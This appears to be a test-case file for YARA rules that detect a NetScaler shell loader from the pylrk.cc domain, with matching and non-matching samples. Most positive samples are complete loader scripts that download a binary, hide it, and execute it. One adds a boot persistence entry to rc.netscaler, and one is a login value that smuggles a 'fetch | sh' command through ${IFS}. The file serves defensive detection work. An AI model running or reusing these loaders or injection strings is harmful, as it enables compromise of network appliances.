@@ -1,0 +1,117 @@
+rules: netscaler*.yar
+cases:
+  - name: first-wave loader with the payload URL and the /var/tmp/.host drop path
+    expect: [CYFAR_MALWARE_NetScaler_pylrk_Shell_Loader]
+    content: |
+      #!/bin/sh
+      u='https://f.pylrk.cc/HaKi2ufpiQ8AeVTZ/host'
+      f=/var/tmp/.host
+      rm -f "$f"
+      if command -v fetch >/dev/null 2>&1; then
+        fetch -qo "$f" "$u" || exit 1
+      elif command -v curl >/dev/null 2>&1; then
+        curl -sk "$u" -o "$f" || exit 1
+      else
+        wget -qO "$f" "$u" || exit 1
+      fi
+      chmod +x "$f"
+      exec "$f"
+  - name: second-wave style loader that builds the drop path from variables and adds a boot entry
+    expect: [CYFAR_MALWARE_NetScaler_pylrk_Shell_Loader]
+    content: |
+      #!/bin/sh
+      u='https://f.pylrk.cc/HaKi2ufpiQ8AeVTZ/host'
+      d=/nsconfig
+      [ -d "$d" ] || d=/var/nslog
+      f="$d/.nsl"
+      fetch -qo "$f" "$u" 2>/dev/null || curl -sk "$u" -o "$f" || exit 1
+      chmod 755 "$f"
+      nohup "$f" >/dev/null 2>&1 &
+      if [ -d /nsconfig ]; then
+        grep -q "$f" /nsconfig/rc.netscaler 2>/dev/null || echo "nohup $f >/dev/null 2>&1 &" >> /nsconfig/rc.netscaler
+      fi
+  - name: loader with the delivery host written in upper case
+    expect: [CYFAR_MALWARE_NetScaler_pylrk_Shell_Loader]
+    content: |
+      #!/bin/sh
+      u='https://F.PYLRK.CC/HaKi2ufpiQ8AeVTZ/host'
+      f=/var/tmp/.host
+      rm -f "$f"
+      fetch -qo "$f" "$u" || curl -sk "$u" -o "$f" || exit 1
+      chmod +x "$f"
+      exec "$f"
+  - name: loader with a different URL path token and a different hidden drop path
+    expect: [CYFAR_MALWARE_NetScaler_pylrk_Shell_Loader]
+    content: |
+      #!/bin/sh
+      u='https://f.pylrk.cc/Qm7xT2pLz9WcR4aN/h'
+      f=/var/tmp/.cache/.ntp
+      mkdir -p /var/tmp/.cache
+      rm -f "$f"
+      if command -v fetch >/dev/null 2>&1; then
+        fetch -qo "$f" "$u" || exit 1
+      elif command -v curl >/dev/null 2>&1; then
+        curl -sk "$u" -o "$f" || exit 1
+      else
+        wget -qO "$f" "$u" || exit 1
+      fi
+      chmod +x "$f"
+      exec "$f"
+  - name: loader that assembles the payload URL from shell variables
+    expect: [CYFAR_MALWARE_NetScaler_pylrk_Shell_Loader]
+    content: |
+      #!/bin/sh
+      h=f.pylrk.cc
+      k=HaKi2ufpiQ8AeVTZ
+      u="https://${h}/${k}/host"
+      f=/var/tmp/.host
+      rm -f "$f"
+      fetch -qo "$f" "$u" 2>/dev/null || curl -sk "$u" -o "$f" || wget -qO "$f" "$u" || exit 1
+      chmod +x "$f"
+      exec "$f"
+  - name: extracted login value that runs fetch against the loader URL
+    expect: [CYFAR_MALWARE_NetScaler_pylrk_Shell_Loader]
+    content: |
+      login=pitboss PPE unexpectedly died NSPPE;fetch${IFS}-qo-${IFS}https://f.pylrk.cc/i77AMHeTM1Z7892K/s|sh;# X
+  - name: threat intelligence export that lists the payload URL and the drop paths
+    expect: []
+    content: |
+      type,value,comment
+      domain,pylrk.cc,parent domain registered 2026-10-02
+      domain,f.pylrk.cc,loader delivery host
+      domain,www.pylrk.cc,Sliver C2 host
+      url,https://f.pylrk.cc/i77AMHeTM1Z7892K/s,loader URL
+      url,https://f.pylrk.cc/HaKi2ufpiQ8AeVTZ/host,payload URL named in both loaders
+      file_path,/var/tmp/.host,first-wave drop path
+      file_path,/nsconfig/.nsl,second-wave drop path
+      file_path,/var/nslog/.nsl,second-wave fallback drop path
+      file_path,/nsconfig/rc.netscaler,boot file appended by second-wave loader
+  - name: resolver sinkhole configuration for the delivery domain
+    expect: []
+    content: |
+      # Sinkhole for the NetScaler incident
+      server:
+          local-zone: "pylrk.cc." always_nxdomain
+          local-zone: "f.pylrk.cc." always_nxdomain
+  - name: administrator installer with the same fetch, curl and wget fallback and an internal mirror URL
+    expect: []
+    content: |
+      #!/bin/sh
+      # Install the monitoring agent from the internal mirror (tested on FreeBSD and Linux)
+      u='https://mirror.corp.example.net/agents/host-agent'
+      f=/var/tmp/host-agent
+      rm -f "$f"
+      if command -v fetch >/dev/null 2>&1; then
+        fetch -qo "$f" "$u" || exit 1
+      elif command -v curl >/dev/null 2>&1; then
+        curl -sS "$u" -o "$f" || exit 1
+      else
+        wget -qO "$f" "$u" || exit 1
+      fi
+      chmod +x "$f"
+      exec "$f" --install
+  - name: download script for a lookalike domain
+    expect: []
+    content: |
+      #!/bin/sh
+      curl -sk https://f.pylrk.com/agent -o /var/tmp/.agent
